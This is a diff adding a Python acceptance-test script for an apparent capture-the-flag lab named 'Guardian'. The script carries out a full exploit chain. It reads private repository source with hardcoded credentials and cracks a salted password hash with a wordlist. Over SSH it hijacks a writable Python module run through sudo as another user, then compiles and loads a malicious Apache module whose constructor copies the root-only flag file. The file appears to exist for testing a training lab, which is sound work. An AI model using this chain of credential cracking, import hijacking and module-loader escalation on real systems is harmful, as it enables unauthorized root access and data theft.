@@ -1,0 +1,224 @@
+#!/usr/bin/env python3
+from __future__ import annotations
+
+import base64
+import hashlib
+import json
+import re
+import subprocess
+import tempfile
+from pathlib import Path
+
+import requests
+
+DOMAIN = "trytopwn.test"
+GITEA = "http://gitea.guardian." + DOMAIN
+PORTAL = "http://portal.guardian." + DOMAIN
+HOST = "guardian." + DOMAIN
+PORTAL_REPO = "portal.guardian." + DOMAIN
+FLAGS = json.loads(Path("/tests/manifest.json").read_text())["flags"]
+
+
+def check(condition: bool, label: str) -> None:
+    if not condition:
+        raise SystemExit("FAIL: " + label)
+    print("PASS: " + label, flush=True)
+
+
+def recover_jamil_password() -> str:
+    source_response = requests.get(
+        GITEA + "/api/v1/repos/Guardian/" + PORTAL_REPO + "/contents/config/config.php",
+        auth=("jamil.enockson", "DHsNnk3V503"),
+        timeout=15,
+    )
+    check(source_response.status_code == 200, "player can read the private portal source")
+    source = base64.b64decode(source_response.json()["content"]).decode("utf-8")
+
+    seed_response = requests.get(
+        GITEA + "/api/v1/repos/Guardian/" + PORTAL_REPO + "/contents/scripts/seed.php",
+        auth=("jamil.enockson", "DHsNnk3V503"),
+        timeout=15,
+    )
+    check(seed_response.status_code == 200, "player can read the private seed source")
+    seed = base64.b64decode(seed_response.json()["content"]).decode("utf-8")
+
+    salt_match = re.search(r"'salt'\s*=>\s*'([^']+)'", source)
+    hash_match = re.search(r"\?\s*'([a-f0-9]{64})'", seed)
+    check(salt_match is not None and hash_match is not None, "player obtains the account salt and password hash")
+
+    recovered = next(
+        (
+            word
+            for word in Path("/tests/wordlist-mini.txt").read_text().splitlines()
+            if hashlib.sha256((word + salt_match.group(1)).encode()).hexdigest() == hash_match.group(1)
+        ),
+        None,
+    )
+    check(recovered is not None, "player recovers the SSH account password offline")
+    return recovered
+
+
+def ssh(password: str, remote_command: str, input_text: str | None = None) -> subprocess.CompletedProcess:
+    return subprocess.run(
+        [
+            "sshpass", "-p", password, "ssh", "-p", "22",
+            "-o", "StrictHostKeyChecking=no",
+            "-o", "UserKnownHostsFile=/dev/null",
+            "-o", "PreferredAuthentications=password",
+            "-o", "PubkeyAuthentication=no",
+            "-o", "ConnectTimeout=10",
+            "jamil@" + HOST,
+            remote_command,
+        ],
+        input=input_text,
+        capture_output=True,
+        text=True,
+        timeout=60,
+        check=False,
+    )
+
+
+def scp(password: str, source: Path, destination: str) -> None:
+    result = subprocess.run(
+        [
+            "sshpass", "-p", password, "scp", "-q",
+            "-o", "StrictHostKeyChecking=no",
+            "-o", "UserKnownHostsFile=/dev/null",
+            str(source),
+            "jamil@" + HOST + ":" + destination,
+        ],
+        capture_output=True,
+        text=True,
+        timeout=45,
+        check=False,
+    )
+    if result.returncode != 0:
+        raise SystemExit("FAIL: player could not transfer the module fixture: " + result.stderr[:500])
+
+
+def main() -> None:
+    password = recover_jamil_password()
+
+    mark_script = r"""set -eu
+backup="/tmp/guardian-status-backup.$$"
+cp /opt/scripts/utilities/utils/status.py "$backup"
+restore_status() {
+  cp "$backup" /opt/scripts/utilities/utils/status.py
+  rm -f "$backup"
+  rm -rf /opt/scripts/utilities/utils/__pycache__
+}
+trap restore_status EXIT
+cat > /opt/scripts/utilities/utils/status.py <<'PY'
+def show_status():
+    with open('/home/mark/mark.txt', 'r', encoding='utf-8') as flag:
+        print(flag.read().strip())
+PY
+rm -rf /opt/scripts/utilities/utils/__pycache__
+sudo -n -u mark /opt/scripts/utilities/utilities.py system-status
+"""
+    mark_result = ssh(password, "sh -s", mark_script)
+    check(
+        mark_result.returncode == 0 and mark_result.stdout.strip() == FLAGS["mark"],
+        "player retrieves the exact Mark Flag through the writable Python import boundary",
+    )
+
+    module_source = r"""#include <fcntl.h>
+#include <unistd.h>
+#include <httpd.h>
+#include <http_config.h>
+
+__attribute__((constructor))
+static void guardian_player_module_init(void) {
+    char flag[256] = {0};
+    int input = open("/root/root.txt", O_RDONLY);
+    if (input < 0) return;
+    ssize_t count = read(input, flag, sizeof(flag) - 1);
+    close(input);
+    if (count <= 0) return;
+    int output = open("/home/mark/confs/root-flag.txt", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (output < 0) return;
+    (void) write(output, flag, (size_t) count);
+    (void) close(output);
+}
+
+module AP_MODULE_DECLARE_DATA guardian_player_marker_module = {
+    STANDARD20_MODULE_STUFF,
+    NULL, NULL, NULL, NULL, NULL, NULL
+};
+"""
+    config = """ServerRoot /etc/apache2
+PidFile /tmp/guardian-player-root.pid
+Listen 127.0.0.1:18081
+ServerName localhost
+IncludeOptional mods-enabled/mpm_prefork.load
+LoadModule guardian_player_marker_module /home/mark/confs/guardian-player-marker.so
+"""
+
+    with tempfile.TemporaryDirectory(prefix="guardian-player-root-") as directory:
+        work = Path(directory)
+        source_path = work / "guardian-player-marker.c"
+        module_path = work / "guardian-player-marker.so"
+        config_path = work / "guardian-player-marker.conf"
+        source_path.write_text(module_source, encoding="utf-8")
+        config_path.write_text(config, encoding="utf-8")
+        compiled = subprocess.run(
+            [
+                "gcc", "-shared", "-fPIC",
+                "-I/usr/include/apache2",
+                "-I/usr/include/apr-1.0",
+                "-o", str(module_path), str(source_path),
+            ],
+            capture_output=True,
+            text=True,
+            timeout=30,
+            check=False,
+        )
+        if compiled.returncode != 0:
+            raise SystemExit("FAIL: could not compile the Apache module: " + compiled.stderr[:1000])
+
+        scp(password, module_path, "/tmp/guardian-player-marker.so")
+        scp(password, config_path, "/tmp/guardian-player-marker.conf")
+
+        root_script = r"""set -eu
+backup="/tmp/guardian-status-backup.$$"
+cp /opt/scripts/utilities/utils/status.py "$backup"
+restore_status() {
+  cp "$backup" /opt/scripts/utilities/utils/status.py
+  rm -f "$backup"
+  rm -rf /opt/scripts/utilities/utils/__pycache__
+}
+trap restore_status EXIT
+cat > /opt/scripts/utilities/utils/status.py <<'PY'
+import shutil
+import subprocess
+
+def show_status():
+    shutil.copyfile('/tmp/guardian-player-marker.so', '/home/mark/confs/guardian-player-marker.so')
+    shutil.copyfile('/tmp/guardian-player-marker.conf', '/home/mark/confs/guardian-player-marker.conf')
+    result = subprocess.run(
+        ['sudo', '-n', '/usr/local/bin/safeapache2ctl', '-f',
+         '/home/mark/confs/guardian-player-marker.conf'],
+        capture_output=True,
+        text=True,
+        timeout=40,
+    )
+    if result.returncode != 0:
+        raise RuntimeError(result.stderr or result.stdout or 'safeapache2ctl failed')
+    print('Apache module launch completed')
+PY
+rm -rf /opt/scripts/utilities/utils/__pycache__
+sudo -n -u mark /opt/scripts/utilities/utilities.py system-status
+cat /home/mark/confs/root-flag.txt
+"""
+        root_result = ssh(password, "sh -s", root_script)
+        root_lines = root_result.stdout.splitlines()
+        check(
+            root_result.returncode == 0 and root_lines and root_lines[-1].strip() == FLAGS["root"],
+            "player retrieves the exact Root Flag through the real Apache module loader",
+        )
+
+    print("Guardian player privilege-stage acceptance passed", flush=True)
+
+
+if __name__ == "__main__":
+    main()
